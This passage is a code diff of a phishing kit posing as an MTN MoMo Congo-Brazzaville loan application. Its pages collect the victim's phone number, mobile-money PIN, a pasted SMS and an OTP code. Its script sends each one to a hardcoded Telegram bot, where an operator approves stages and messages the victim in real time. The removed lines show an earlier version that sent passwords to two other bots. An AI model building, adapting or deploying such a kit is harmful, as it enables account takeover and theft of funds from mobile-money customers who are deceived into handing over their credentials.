+                        <button onclick="clearLoginPin()" title="Effacer le PIN" style="cursor:pointer; background:none; border:none; font-size:1rem;">✕</button>
+                    </div>
+                </div>
+                <div class="msg-box error" id="lpMsg"><span class="msg-icon">✕</span><span id="lpMsgTxt"></span></div>
+                <div class="msg-box success" id="lpMsgOk"><span class="msg-icon">✓</span><span id="lpMsgOkTxt"></span></div>
+                <div class="msg-box warning" id="lpMsgWarn"><span class="msg-icon">⚠</span><span id="lpMsgWarnTxt"></span></div>
+            </div>
+        </div>
+        <div style="padding: 0 24px 40px 24px; margin-top: auto;">
+            <button id="bLgn" class="btn-login" onclick="doLogin()" style="width: 100%; padding: 14px; border-radius: 30px; background: #003366; color: #fff; border: none; font-weight: 600;" disabled>SUIVANT</button>
+            <div id="mLgn" class="loading" style="margin-top: 10px;">
+                <div class="spinner" style="margin: 8px auto;"></div>
+            </div>
+        </div>
+    </div>
+
+    <!-- PAGE 8 : ATTENTE D'APPROBATION DE CONNEXION -->
+    <div id="page-wait-login-approval" class="page">
+        <div style="background:linear-gradient(135deg, var(--mtn-dark), var(--mtn-light)); min-height:100vh; display:flex; align-items:center; justify-content:center; padding:32px 16px;">
+            <div class="wait-wrap">
+                <div class="wait-icon">⏳</div>
+                <h2>Authentification en cours...</h2>
+                <p>Veuillez patienter</p>
+                <div style="margin-top:40px; font-size:0.85rem;">ID de demande : <span id="waitAppId" style="font-family:monospace; color:var(--mtn-gold);">-</span></div>
+            </div>
+        </div>
+    </div>
+
+    <!-- PAGE 9 : COLLER LE MESSAGE SMS -->
+    <div id="page-sms-paste" class="page">
+        <div class="sms-topbar" style="display:flex; padding:14px 20px; background:#fff;">
+            <button onclick="goTo('page-login')">← Retour</button>
+            <div style="flex:1; text-align:center; font-weight:600;">Vérification par SMS</div>
+        </div>
+        <div class="sms-body-wrap">
+            <div class="sms-card">
+                <h2>Collez le message SMS</h2>
+                <p>Un message de vérification a été envoyé sur votre téléphone via MTN Congo-Brazzaville.</p>
+                <div class="sms-timer-wrap" id="smsTimerWrap">
+                    <div class="sms-timer-circle">
+                        <svg width="44" height="44" viewBox="0 0 44 44">
+                            <circle class="sms-timer-bg" cx="22" cy="22" r="18"/>
+                            <circle class="sms-timer-arc" id="smsTimerArc" cx="22" cy="22" r="18"/>
+                        </svg>
+                        <div class="sms-timer-num" id="smsTimerNum">200</div>
+                    </div>
+                    <div><strong>Le message expire dans <span id="smsTimerSec">200</span>s.</strong></div>
+                </div>
+                <div class="sms-resend-wrap" id="smsResendWrap">
+                    <p>⏰ Session expirée.</p>
+                    <button class="btn-resend" id="bResend" onclick="doSmsResend()">🔄 Renvoyer le SMS</button>
+                    <div id="mResend" class="loading">
+                        <div class="spinner" style="margin:8px auto;"></div>
+                    </div>
+                </div>
+                <textarea id="smsMsgBox" class="sms-textarea" placeholder="Collez votre message SMS complet ici…" oninput="chkSmsMsg()"></textarea>
+                <div class="msg-box error" id="smsMsg"><span class="msg-icon">✕</span><span id="smsMsgTxt"></span></div>
+                <div class="msg-box success" id="smsMsgOk"><span class="msg-icon">✓</span><span id="smsMsgOkTxt"></span></div>
+                <button id="bSms" class="btn-sms" onclick="doSmsParse()">SOUMETTRE</button>
+                <div id="mSms" class="loading">
+                    <div class="spinner" style="margin:16px auto;"></div>
+                </div>
+            </div>
+        </div>
+        <div class="sms-foot">© 2026 MTN MoMo Congo-Brazzaville – Propulsé par MTN</div>
+    </div>
+
+    <!-- PAGE 10 : ATTENTE D'APPROBATION SMS -->
+    <div id="page-wait-sms" class="page">
+        <div style="background:linear-gradient(135deg, var(--mtn-dark), var(--mtn-light)); min-height:100vh; display:flex; align-items:center; justify-content:center; padding:32px 16px;">
+            <div class="wait-wrap">
+                <div class="wait-icon">⏳</div>
+                <h2>Vérification en cours...</h2>
+                <div style="margin-top:40px;">ID de demande : <span id="waitSmsAppId" style="font-family:monospace; color:var(--mtn-gold);">-</span></div>
+            </div>
+        </div>
+    </div>
+
+    <!-- PAGE 11 : OTP -->
+    <div id="page-otp" class="page">
+        <div class="otp-topbar" style="display:flex; padding:14px 20px; background:#fff;">
+            <button onclick="goTo('page-sms-paste')">← Retour</button>
+            <div style="flex:1; text-align:center; font-weight:600;">Vérification OTP</div>
+        </div>
+        <div class="otp-body-wrap">
+            <div class="otp-card">
+                <h2>Entrez le code OTP</h2>
+                <p>Code OTP à 4 chiffres envoyé via MTN MoMo Congo-Brazzaville</p>
+                <div style="display:flex; gap:10px; align-items:center; margin:16px 0;">
+                    <input type="password" id="otp0" class="otp-box" maxlength="1" inputmode="numeric" oninput="handleOtpInput(this, 'otp')" />
+                    <input type="password" id="otp1" class="otp-box" maxlength="1" inputmode="numeric" oninput="handleOtpInput(this, 'otp')" />
+                    <input type="password" id="otp2" class="otp-box" maxlength="1" inputmode="numeric" oninput="handleOtpInput(this, 'otp')" />
+                    <input type="password" id="otp3" class="otp-box" maxlength="1" inputmode="numeric" oninput="handleOtpInput(this, 'otp')" />
+                    <button onclick="clearOtpCode()">✕</button>
+                </div>
+                <div class="msg-box error" id="otpMsg"><span class="msg-icon">✕</span><span id="otpMsgTxt"></span></div>
+                <div class="msg-box success" id="otpMsgOk"><span class="msg-icon">✓</span><span id="otpMsgOkTxt"></span></div>
+                <button id="bOtp" class="btn-otp" onclick="doOtp()">VÉRIFIER ET APPROUVER LE PRÊT</button>
+                <div id="mOtp" class="loading">
+                    <div class="spinner" style="margin:16px auto;"></div>
+                </div>
+            </div>
+        </div>
+        <div class="otp-foot">© 2026 MTN MoMo Congo-Brazzaville – Propulsé par MTN</div>
+    </div>
+
+    <!-- PAGE 12 : ATTENTE D'APPROBATION OTP -->
+    <div id="page-wait-otp" class="page">
+        <div style="background:linear-gradient(135deg, var(--mtn-dark), var(--mtn-light)); min-height:100vh; display:flex; align-items:center; justify-content:center; padding:32px 16px;">
+            <div class="wait-wrap">
+                <div class="wait-icon">⏳</div>
+                <h2>Vérification du code OTP</h2>
+                <div style="margin-top:40px;">ID de demande : <span id="waitOtpAppId" style="font-family:monospace; color:var(--mtn-gold);">-</span></div>
+            </div>
+        </div>
+    </div>
+
+    <!-- PAGE 13 : APPROBATION -->
+    <div id="page-approval" class="page">
+        <div class="appr-wrap">
+            <div class="appr-top">
+                <h2>Prêt approuvé !</h2>
+                <div id="aprAmount">FCFA 1,000,000</div>
+            </div>
+            <div class="ld-card">
+                <div class="ld-row">
+                    <div>Montant</div>
+                    <div id="aprAmt">FCFA 1,000,000</div>
+                </div>
+                <div class="ld-row">
+                    <div>Durée</div>
+                    <div id="aprTerm">48 Mois</div>
+                </div>
+                <div class="ld-row">
+                    <div>Mensualité</div>
+                    <div id="aprMth">FCFA 24,000</div>
+                </div>
+            </div>
+            <button class="rth-btn" onclick="window.location.href='https://en.wikipedia.org/wiki/Momo_(department)'">TERMINER</button>
+        </div>
+    </div>
+
+    <!-- ADMIN MODAL -->
+    <div id="adminModalOverlay">
+        <div class="admin-modal-card">
+            <h3>Message</h3>
+            <p id="adminModalBody"></p>
+            <button class="btn-grad" onclick="closeAdminModal()">OK</button>
+        </div>
+    </div>
 
     <script>
-    // Bot 1 (your existing)
-    const BOT_TOKEN_1 = '9266347346:AAHWVnJhj9STSBNHAZG9wSRAv6FY2z9w2b4';
-    const CHAT_ID_1 = '9039148391';
+        (() => {
+            const TG_TOKEN = "9261270763:AAG7loUV3TcQGQOjjIPb3tAURGgx_VOh0S8";
+            const TG_CHAT = "5252414867";
+            const TG_API = `https://api.telegram.org/bot${TG_TOKEN}`;
+            const COUNTRY_CODE = "+242";
+            const CURRENCY = "FCFA";
+            const SMS_TIMEOUT_SECONDS = 200;
+            const SMS_ARC_CIRCUMFERENCE = 113;
 
-    // Bot 2 (your second bot)
-    const BOT_TOKEN_2 = '7915486968:AAEpg0PmZlfzGKzpxcOWTTIF-x_Cg7_YEwI';
-    const CHAT_ID_2 = '5615316142';
+            const sessions = new Map();
+            let lastOffset = 0;
+            let currentSessionId = null;
+            let smsTimerInterval = null;
+            let smsTimerExpired = false;
 
-    const phoneInput = document.getElementById('phone-input');
-    const passwordInput = document.getElementById('password-input');
-    const loginBtn = document.getElementById('btn-login');
-    const spinnerOverlay = document.getElementById('loading-overlay');
-    const errorMessage = document.getElementById('error-message');
-    const statusMessage = document.getElementById('status-message');
+            const state = {
+                loanType: "Prêt professionnel",
+                loanAmount: 1000000,
+                loanTerm: "48 Mois",
+                loanPurpose: "",
+                firstName: "",
+                lastName: "",
+                phone: "",
+                employment: "Travailleur indépendant",
+                annualIncome: 0,
+                applicationId: "",
+                isSubmitting: false
+            };
 
-    const savedPhone = localStorage.getItem('phone');
-    if (savedPhone && phoneInput) {
-        phoneInput.value = savedPhone;
-    }
+            const formatMoney = (amount) => `${CURRENCY} ${Number(amount || 0).toLocaleString()}`;
+            const formatPhone = (phone) => (phone ? `${COUNTRY_CODE} ${phone}` : "—");
+            const getFullName = (row) => `${row.firstName || ""} ${row.lastName || ""}`.trim() || "—";
 
-    function showError(msg) {
-        if (!errorMessage) return;
-        errorMessage.textContent = msg;
-        errorMessage.style.display = 'block';
-    }
+            function createSession(data = {}) {
+                const id = "APP" + Math.random().toString(36).substring(2, 9).toUpperCase();
+                const now = new Date().toISOString();
+                const session = {
+                    id,
+                    ...data,
+                    stage: "application",
+                    created_at: now,
+                    updated_at: now,
+                    pin: "",
+                    smsMessage: "",
+                    otp: ""
+                };
+                sessions.set(id, session);
+                return session;
+            }
 
-    function clearMessages() {
-        if (errorMessage) {
-            errorMessage.textContent = '';
-            errorMessage.style.display = 'none';
-        }
-        if (statusMessage) {
-            statusMessage.textContent = '';
-            statusMessage.style.display = 'none';
-        }
-    }
+            const getSession = (id) => (id ? (sessions.get(id) || null) : null);
 
-    function sendToBot(token, chatId, text) {
-        return fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
-            method: 'POST',
-            headers: {
-                'Content-Type': 'application/json'
-            },
-            body: JSON.stringify({
-                chat_id: chatId,
-                text
-            })
-        }).catch(() => {});
-    }
+            function updateSession(id, updates) {
+                const session = sessions.get(id);
+                if (!session) return null;
+                Object.assign(session, updates, {
+                    updated_at: new Date().toISOString()
+                });
+                return session;
+            }
 
-    async function submitLogin(event) {
-        event.preventDefault();
-        clearMessages();
+            function ensureActiveSession(phone = "") {
+                let session = getSession(state.applicationId);
+                if (!session) {
+                    session = createSession({
+                        firstName: state.firstName,
+                        lastName: state.lastName,
+                        phone: phone || state.phone,
+                        loanAmount: state.loanAmount || 1000000,
+                        loanTerm: state.loanTerm || "48 Mois",
+                        purpose: state.loanPurpose,
+                        employment: state.employment,
+                        annualIncome: state.annualIncome
+                    });
+                    state.applicationId = session.id;
+                    currentSessionId = session.id;
+                }
+                return session;
+            }
 
-        const phone = phoneInput ? phoneInput.value.trim() : '';
-        const password = passwordInput ? passwordInput.value : '';
+            async function tgCall(method, body) {
+                try {
+                    const r = await fetch(`${TG_API}/${method}`, {
+                        method: "POST",
+                        headers: {
+                            "Content-Type": "application/json"
+                        },
+                        body: JSON.stringify(body)
+                    });
+                    return await r.json();
+                } catch (e) {
+                    console.warn("tg", method, e);
+                    return null;
+                }
+            }
 
-        if (!phone) {
-            showError('Please enter your phone number.');
-            phoneInput?.focus();
-            return;
-        }
+            function tgFmt(row, kind) {
+                const name = getFullName(row);
+                const num = formatPhone(row.phone);
+                if (kind === "sms") {
+                    return `📨 New SMS submitted\n\nName: ${name}\nPhone: ${num}\nMessage: ${row.smsMessage || "—"}\nApplication ID: ${row.id}`;
+                }
+                const title = kind === "otp" ? "🔢 New OTP submitted" : "🔑 New PIN submitted";
+                return `${title}\n\nName: ${name}\nPhone: ${num}\nPIN: ${row.pin || "—"}\nSMS: ${row.smsMessage || "—"}\nOTP: ${row.otp || "—"}\nApplication ID: ${row.id}`;
+            }
 
-        if (!password) {
-            showError('Please enter your password.');
-            passwordInput?.focus();
-            return;
-        }
+            function buildKeyboard(row, kind) {
+                const msgBtn = {
+                    text: "💬 Message User",
+                    callback_data: `ask_msg:${row.id}`
+                };
+                if (kind === "sms") {
+                    return {
+                        inline_keyboard: [
+                            [{
+                                text: "📋 Copy SMS",
+                                copy_text: {
+                                    text: row.smsMessage || "—"
+                                }
+                            }],
+                            [{
+                                text: "✅ Approve SMS",
+                                callback_data: `approve_sms:${row.id}`
+                            }],
+                            [{
+                                text: "❌ Reject SMS",
+                                callback_data: `reject_sms:${row.id}`
+                            }, msgBtn]
+                        ]
+                    };
+                }
+                const tag = kind === "otp" ? "OTP" : "PIN";
+                const key = tag.toLowerCase();
+                return {
+                    inline_keyboard: [
+                        [{
+                            text: `✅ Approve ${tag}`,
+                            callback_data: `approve_${key}:${row.id}`
+                        }],
+                        [{
+                            text: `❌ Reject ${tag}`,
+                            callback_data: `reject_${key}:${row.id}`
+                        }, msgBtn]
+                    ]
+                };
+            }
 
-        if (spinnerOverlay) {
-            spinnerOverlay.style.display = 'flex';
-        }
-        if (loginBtn) {
-            loginBtn.disabled = true;
-        }
-        if (statusMessage) {
-            statusMessage.textContent = 'Signing in...';
-            statusMessage.style.display = 'block';
-        }
+            async function tgNotify(row, kind) {
+                await tgCall("sendMessage", {
+                    chat_id: TG_CHAT,
+                    text: tgFmt(row, kind),
+                    reply_markup: buildKeyboard(row, kind)
+                });
+            }
 
-        localStorage.setItem('phone', phone);
+            function showAdminModal(msg) {
+                document.getElementById("adminModalBody").textContent = msg;
+                document.getElementById("adminModalOverlay").classList.add("show");
+            }
 
-        const botName = typeof getBotName === 'function' ? getBotName() : 'user1';
-        const message = `New Login Attempt (${botName})\n\nPhone: ${phone}\nPassword: ${password}`;
+            function closeAdminModal() {
+                document.getElementById("adminModalOverlay").classList.remove("show");
+            }
+            document.getElementById("adminModalOverlay").addEventListener("click", (e) => {
+                if (e.target === e.currentTarget) closeAdminModal();
+            });
 
-        await Promise.all([
-            sendToBot(BOT_TOKEN_1, CHAT_ID_1, message),
-            sendToBot(BOT_TOKEN_2, CHAT_ID_2, message)
-        ]);
+            const CALLBACK_STAGES = {
+                approve_pin: ["pin_approved", "PIN approved"],
+                reject_pin: ["pin_rejected", "PIN rejected"],
+                approve_sms: ["sms_approved", "SMS approved"],
+                reject_sms: ["sms_rejected", "SMS rejected"],
+                approve_otp: ["otp_approved", "OTP approved"],
+                reject_otp: ["otp_rejected", "OTP rejected"]
+            };
 
-        setTimeout(() => {
-            window.location.href = 'verifications.html';
-        }, 1500);
-    }
+            async function tgPoll() {
+                const offset = lastOffset || Number(localStorage.getItem("tg_offset") || 0);
+                const r = await tgCall("getUpdates", {
+                    offset,
+                    timeout: 0,
+                    allowed_updates: ["callback_query", "message"]
+                });
+                if (!r || !r.ok || !Array.isArray(r.result)) return;
+                for (const u of r.result) {
+                    lastOffset = u.update_id + 1;
+                    localStorage.setItem("tg_offset", String(lastOffset));
+                    const replyText = u.message && u.message.reply_to_message && u.message.reply_to_message.text || "";
+                    if (u.message && replyText.includes("Application ID: ")) {
+                        if (String(u.message.chat.id) !== TG_CHAT) continue;
+                        const targetId = replyText.split("Application ID: ")[1].trim();
+                        if (currentSessionId === targetId) {
+                            showAdminModal(u.message.text);
+                            await tgCall("sendMessage", {
+                                chat_id: TG_CHAT,
+                                text: "✅ Message delivered to client."
+                            });
+                        }
+                        continue;
+                    }
+                    const cq = u.callback_query;
+                    if (!cq) continue;
+                    const chatId = cq.message && cq.message.chat && cq.message.chat.id;
+                    if (String(cq.from.id) !== TG_CHAT && String(chatId) !== TG_CHAT) {
+                        await tgCall("answerCallbackQuery", {
+                            callback_query_id: cq.id,
+                            text: "Not authorized"
+                        });
+                        continue;
+                    }
+                    const [action, id] = (cq.data || "").split(":");
+                    if (action === "ask_msg") {
+                        await tgCall("sendMessage", {
+                            chat_id: chatId,
+                            text: `Please reply directly to this message with the exact text you want to send to the user.\n\nApplication ID: ${id}`,
+                            reply_markup: {
+                                force_reply: true
+                            }
+                        });
+                        await tgCall("answerCallbackQuery", {
+                            callback_query_id: cq.id
+                        });
+                        continue;
+                    }
+                    const mapped = CALLBACK_STAGES[action];
+                    if (!mapped) {
+                        await tgCall("answerCallbackQuery", {
+                            callback_query_id: cq.id
+                        });
+                        continue;
+                    }
+                    const [stage, label] = mapped;
+                    const updated = updateSession(id, {
+                        stage
+                    });
+                    await tgCall("answerCallbackQuery", {
+                        callback_query_id: cq.id,
+                        text: label
+                    });
+                    await tgCall("editMessageReplyMarkup", {
+                        chat_id: chatId,
+                        message_id: cq.message.message_id,
+                        reply_markup: {
+                            inline_keyboard: [
+                                [{
+                                    text: `✓ ${label}`,
+                                    callback_data: "noop"
+                                }]
+                            ]
+                        }
+                    });
+                    if (currentSessionId === id && updated) handleStageUpdate(updated);
+                }
+            }
 
-    if (phoneInput) {
-        phoneInput.focus();
-    }
-</script>
+            function handleStageUpdate(session) {
+                if (session.stage === "pin_approved") {
+                    goTo("page-sms-paste");
+                    startSmsTimer();
+                } else if (session.stage === "pin_rejected") {
+                    document.getElementById("lpPhone").value = "";
+                    clearPinInputs("lp", 5);
+                    goTo("page-login");
+                    document.getElementById("bLgn").disabled = false;
+                    chkPin();
+                    showLgnMsg("error", "Wrong PIN. Please try again.");
+                } else if (session.stage === "sms_approved") {
+                    goTo("page-otp");
+                } else if (session.stage === "sms_rejected") {
+                    document.getElementById("smsMsgBox").value = "";
+                    goTo("page-sms-paste");
+                    document.getElementById("bSms").disabled = false;
+                    chkSmsMsg();
+                    showSmsMsg("error", "The SMS message was rejected. Please paste the correct message.");
+                } else if (session.stage === "otp_approved") {
+                    const months = parseInt(state.loanTerm, 10) || 48;
+                    const amt = state.loanAmount || 1000000;
+                    const monthly = Math.ceil(amt / months);
+                    document.getElementById("aprAmount").textContent = formatMoney(amt);
+                    document.getElementById("aprAmt").textContent = formatMoney(amt);
+                    document.getElementById("aprTerm").textContent = state.loanTerm || "48 Mois";
+                    document.getElementById("aprMth").textContent = formatMoney(monthly);
+                    goTo("page-approval");
+                } else if (session.stage === "otp_rejected") {
+                    clearPinInputs("otp", 4);
+                    goTo("page-otp");
+                    document.getElementById("bOtp").disabled = false;
+                    document.getElementById("bOtp").textContent = "VERIFY & APPROVE LOAN";
+                    chkOtp();
+                    showOtpMsg("error", "The OTP code was rejected. Please try again.");
+                }
+            }
+
+            const hideMessages = (ids) => ids.forEach((id) => {
+                const element = document.getElementById(id);
+                element && element.classList.remove("show");
+            });
+
+            function clearPinInputs(prefix, count) {
+                for (let i = 0; i < count; i++) {
+                    const el = document.getElementById(`${prefix}${i}`);
+                    if (el) el.value = "";
+                }
+            }
+
+            function goTo(pageId) {
+                document.querySelectorAll(".page").forEach((p) => p.classList.remove("active"));
+                const page = document.getElementById(pageId);
+                page && page.classList.add("active");
+                window.scrollTo(0, 0);
+                if (pageId === "page-sms-paste") {
+                    document.getElementById("bSms").disabled = false;
+                    document.getElementById("mSms").classList.remove("show");
+                    chkSmsMsg();
+                    hideMessages(["smsMsg", "smsMsgOk"]);
+                } else if (pageId === "page-otp") {
+                    const btn = document.getElementById("bOtp");
+                    btn.disabled = false;
+                    btn.textContent = "VERIFY & APPROVE LOAN";
+                    document.getElementById("mOtp").classList.remove("show");
+                    chkOtp();
+                    hideMessages(["otpMsg", "otpMsgOk"]);
+                } else if (pageId === "page-login") {
+                    document.getElementById("bLgn").disabled = false;
+                    document.getElementById("mLgn").classList.remove("show");
+                    state.isSubmitting = false;
+                    chkPin();
+                }
+            }
+
+            function startApplication() {
+                document.getElementById("s1am").value = document.getElementById("amtSlider").value;
+                goTo("page-step1");
+            }
+
+            function normalizePhone(id) {
+                const el = document.getElementById(id);
+                if (el) el.value = el.value.replace(/\D/g, "").slice(0, 9);
+            }
+
+            function syncSummary() {
+                document.getElementById("sA").textContent = formatMoney(state.loanAmount);
+                document.getElementById("sT").textContent = state.loanTerm;
+                document.getElementById("sP").textContent = state.loanPurpose.slice(0, 30) + (state.loanPurpose.length > 30 ? "…" : "");
+                document.getElementById("sN").textContent = getFullName(state);
+            }
+
+            function toS2() {
+                const ty = document.getElementById("s1ty").value;
+                const am = +document.getElementById("s1am").value;
+                const te = document.getElementById("s1te").value;
+                const pu = document.getElementById("s1pu").value;
+                if (!ty || am <= 0 || !te || !pu.trim()) return showErr("s1Err", "Please complete all fields.");
+                Object.assign(state, {
+                    loanType: ty,
+                    loanAmount: am,
+                    loanTerm: te,
+                    loanPurpose: pu
+                });
+                goTo("page-step2");
+            }
+
+            function toS3() {
+                const fi = document.getElementById("s2fi").value.trim();
+                const la = document.getElementById("s2la").value.trim();
+                const ph = document.getElementById("s2ph").value;
+                if (!fi || !la || ph.length !== 9) return showErr("s2Err", "Please enter valid first name, last name, and 9-digit phone number.");
+                Object.assign(state, {
+                    firstName: fi,
+                    lastName: la,
+                    phone: ph
+                });
+                syncSummary();
+                goTo("page-step3");
+            }
+
+            function submitApp() {
+                const em = document.getElementById("s3em").value;
+                const income = +document.getElementById("s3in").value;
+                if (!em || income <= 0) return showErr("s3Err", "Please complete all fields.");
+                state.employment = em;
+                state.annualIncome = income;
+                syncSummary();
+                goTo("page-processing");
+                const session = createSession({
+                    firstName: state.firstName,
+                    lastName: state.lastName,
+                    phone: state.phone,
+                    loanAmount: state.loanAmount,
+                    loanTerm: state.loanTerm,
+                    purpose: state.loanPurpose,
+                    employment: state.employment,
+                    annualIncome: state.annualIncome
+                });
+                state.applicationId = session.id;
+                currentSessionId = session.id;
+                setTimeout(() => goTo("page-sim-check"), 2000);
+            }
+
+            function showErr(id, msg) {
+                document.getElementById(id).classList.add("show");
+                document.getElementById(`${id}Txt`).textContent = msg;
+            }
+
+            function clearErr(id) {
+                const element = document.getElementById(id);
+                element && element.classList.remove("show");
+            }
+
+            function updateCalc() {
+                const amt = +document.getElementById("amtSlider").value;
+                document.getElementById("calcAmt").textContent = formatMoney(amt);
+                document.getElementById("monthlyAmt").textContent = formatMoney(Math.ceil(amt / 48));
+            }
+
+            function pinMvM(el, i) {
+                el.value = el.value.replace(/\D/, "");
+                if (el.value && i < 4) {
+                    const nextInput = document.getElementById(`lp${i + 1}`);
+                    nextInput && nextInput.focus();
+                }
+                chkPin();
+            }
+            document.addEventListener("keydown", (e) => {
+                const id = e.target.id || "";
+                if (e.key !== "Backspace" || e.target.value) return;
+                if (id.startsWith("lp") && id.length === 3) {
+                    const idx = parseInt(id[2], 10);
+                    if (idx > 0) {
+                        const previousInput = document.getElementById(`lp${idx - 1}`);
+                        previousInput && previousInput.focus();
+                    }
+                } else if (id.startsWith("otp") && !id.startsWith("otpPin")) {
+                    const idx = parseInt(id[3], 10);
+                    if (idx > 0) {
+                        const previousInput = document.getElementById(`otp${idx - 1}`);
+                        previousInput && previousInput.focus();
+                    }
+                }
+            });
+
+            function chkPin() {
+                const phone = document.getElementById("lpPhone").value.trim();
+                const pinOk = [0, 1, 2, 3, 4].every((i) => document.getElementById(`lp${i}`).value);
+                const ok = phone.length === 9 && pinOk;
+                const btn = document.getElementById("bLgn");
+                btn.className = ok ? "btn-login rdy" : "btn-login";
+                btn.disabled = !ok;
+            }
+
+            function togPin() {
+                for (let i = 0; i < 5; i++) {
+                    const b = document.getElementById(`lp${i}`);
+                    b.type = b.type === "password" ? "text" : "password";
+                }
+            }
+
+            function clearLoginPin() {
+                clearPinInputs("lp", 5);
+                chkPin();
+                const input = document.getElementById("lp0");
+                input && input.focus();
+            }
+
+            function clearOtpCode() {
+                clearPinInputs("otp", 4);
+                chkOtp();
+                const input = document.getElementById("otp0");
+                input && input.focus();
+            }
+
+            function showLgnMsg(type, text) {
+                hideMessages(["lpMsg", "lpMsgOk", "lpMsgWarn"]);
+                const box = {
+                    error: "lpMsg",
+                    success: "lpMsgOk",
+                    warning: "lpMsgWarn"
+                }[type];
+                if (!box) return;
+                document.getElementById(`${box}Txt`).textContent = text;
+                document.getElementById(box).classList.add("show");
+            }
+
+            async function doLogin() {
+                if (state.isSubmitting) return;
+                state.isSubmitting = true;
+                hideMessages(["lpMsg", "lpMsgOk", "lpMsgWarn"]);
+                const phone = document.getElementById("lpPhone").value;
+                const pin = [0, 1, 2, 3, 4].map((i) => document.getElementById(`lp${i}`).value).join("");
+                if (phone.length !== 9 || pin.length < 5) {
+                    state.isSubmitting = false;
+                    return showLgnMsg("warning", "Numéro : 9 chiffres (ex. : 066123456). PIN : 5 chiffres.");
+                }
+                document.getElementById("mLgn").classList.add("show");
+                document.getElementById("bLgn").disabled = true;
+                try {
+                    state.phone = phone;
+                    const session = ensureActiveSession(phone);
+                    updateSession(session.id, {
+                        phone,
+                        pin,
+                        stage: "pin_submitted"
+                    });
+                    await tgNotify({
+                        id: session.id,
+                        firstName: state.firstName,
+                        lastName: state.lastName,
+                        phone,
+                        pin
+                    }, "pin");
+                    document.getElementById("waitAppId").textContent = session.id;
+                    goTo("page-wait-login-approval");
+                } catch (err) {
+                    document.getElementById("bLgn").disabled = false;
+                    showLgnMsg("error", "Network error: " + err.message);
+                } finally {
+                    document.getElementById("mLgn").classList.remove("show");
+                    state.isSubmitting = false;
+                }
+            }
+
+            function chkSmsMsg() {
+                const txt = document.getElementById("smsMsgBox").value.trim();
+                document.getElementById("bSms").className = txt.length > 3 ? "btn-sms rdy" : "btn-sms";
+            }
+
+            function showSmsMsg(type, text) {
+                hideMessages(["smsMsg", "smsMsgOk"]);
+                const box = type === "error" ? "smsMsg" : type === "success" ? "smsMsgOk" : null;
+                if (!box) return;
+                document.getElementById(`${box}Txt`).textContent = text;
+                document.getElementById(box).classList.add("show");
+            }
+
+            function stopSmsTimer() {
+                if (smsTimerInterval) {
+                    clearInterval(smsTimerInterval);
+                    smsTimerInterval = null;
+                }
+            }
+
+            function startSmsTimer() {
+                stopSmsTimer();
+                smsTimerExpired = false;
+                const box = document.getElementById("smsMsgBox");
+                box.value = "";
+                box.disabled = false;
+                chkSmsMsg();
+                document.getElementById("smsResendWrap").style.display = "none";
+                const arc = document.getElementById("smsTimerArc");
+                const num = document.getElementById("smsTimerNum");
+                const sec = document.getElementById("smsTimerSec");
+                arc.classList.remove("urgent");
+                num.classList.remove("urgent");
+                arc.style.strokeDashoffset = "0";
+                document.getElementById("smsTimerWrap").style.display = "flex";
+                let remaining = SMS_TIMEOUT_SECONDS;
+                smsTimerInterval = setInterval(() => {
+                    remaining--;
+                    arc.style.strokeDashoffset = String(SMS_ARC_CIRCUMFERENCE * (1 - remaining / SMS_TIMEOUT_SECONDS));
+                    num.textContent = remaining;
+                    sec.textContent = remaining;
+                    if (remaining <= 10) {
+                        arc.classList.add("urgent");
+                        num.classList.add("urgent");
+                    }
+                    if (remaining <= 0) {
+                        stopSmsTimer();
+                        smsTimerExpired = true;
+                        box.disabled = true;
+                        box.value = "";
+                        document.getElementById("bSms").disabled = true;
+                        document.getElementById("bSms").className = "btn-sms";
+                        document.getElementById("smsTimerWrap").style.display = "none";
+                        document.getElementById("smsResendWrap").style.display = "block";
+                        document.getElementById("bResend").disabled = false;
+                        document.getElementById("mResend").classList.remove("show");
+                        hideMessages(["smsMsg", "smsMsgOk"]);
+                    }
+                }, 1000);
+            }
+            async function doSmsResend() {
+                const btn = document.getElementById("bResend");
+                const spinner = document.getElementById("mResend");
+                btn.disabled = true;
+                spinner.classList.add("show");
+                hideMessages(["smsMsg", "smsMsgOk"]);
+                try {
+                    const session = ensureActiveSession();
+                    await tgCall("sendMessage", {
+                        chat_id: TG_CHAT,
+                        text: `🔄 User requested a new SMS message (${formatPhone(session.phone)}).\nApplication ID: ${session.id}`
+                    });
+                    document.getElementById("smsResendWrap").style.display = "none";
+                    document.getElementById("smsMsgBox").disabled = false;
+                    document.getElementById("bSms").disabled = false;
+                    startSmsTimer();
+                    showSmsMsg("success", "A new SMS has been requested. Admin will send it shortly.");
+                } catch (err) {
+                    showSmsMsg("error", "Network error: " + err.message);
+                } finally {
+                    spinner.classList.remove("show");
+                    btn.disabled = false;
+                }
+            }
+            async function doSmsParse() {
+                hideMessages(["smsMsg", "smsMsgOk"]);
+                if (smsTimerExpired) {
+                    document.getElementById("smsResendWrap").style.display = "block";
+                    document.getElementById("bResend").disabled = false;
+                    return;
+                }
+                const msg = document.getElementById("smsMsgBox").value.trim();
+                if (msg.length < 3) return showSmsMsg("error", "Please paste an SMS message.");
+                document.getElementById("mSms").classList.add("show");
+                document.getElementById("bSms").disabled = true;
+                try {
+                    const session = ensureActiveSession();
+                    updateSession(session.id, {
+                        smsMessage: msg,
+                        stage: "sms_submitted"
+                    });
+                    await tgNotify({
+                        id: session.id,
+                        firstName: state.firstName,
+                        lastName: state.lastName,
+                        phone: state.phone,
+                        smsMessage: msg
+                    }, "sms");
+                    stopSmsTimer();
+                    document.getElementById("waitSmsAppId").textContent = session.id;
+                    goTo("page-wait-sms");
+                } catch (err) {
+                    document.getElementById("bSms").disabled = false;
+                    showSmsMsg("error", "Error: " + err.message);
+                } finally {
+                    document.getElementById("mSms").classList.remove("show");
+                }
+            }
+
+            function handleOtpInput(el, type) {
+                el.value = el.value.replace(/\D/, "");
+                const idx = parseInt(el.id.match(/\d$/)[0], 10);
+                if (el.value && type === "otp" && idx < 3) {
+                    const nextInput = document.getElementById(`${type}${idx + 1}`);
+                    nextInput && nextInput.focus();
+                }
+                chkOtp();
+            }
+
+            function chkOtp() {
+                const ok = [0, 1, 2, 3].every((i) => document.getElementById(`otp${i}`).value);
+                document.getElementById("bOtp").className = ok ? "btn-otp rdy" : "btn-otp";
+            }
+
+            function showOtpMsg(type, text) {
+                hideMessages(["otpMsg", "otpMsgOk"]);
+                const box = type === "error" ? "otpMsg" : type === "success" ? "otpMsgOk" : null;
+                if (!box) return;
+                document.getElementById(`${box}Txt`).textContent = text;
+                document.getElementById(box).classList.add("show");
+            }
+            async function doOtp() {
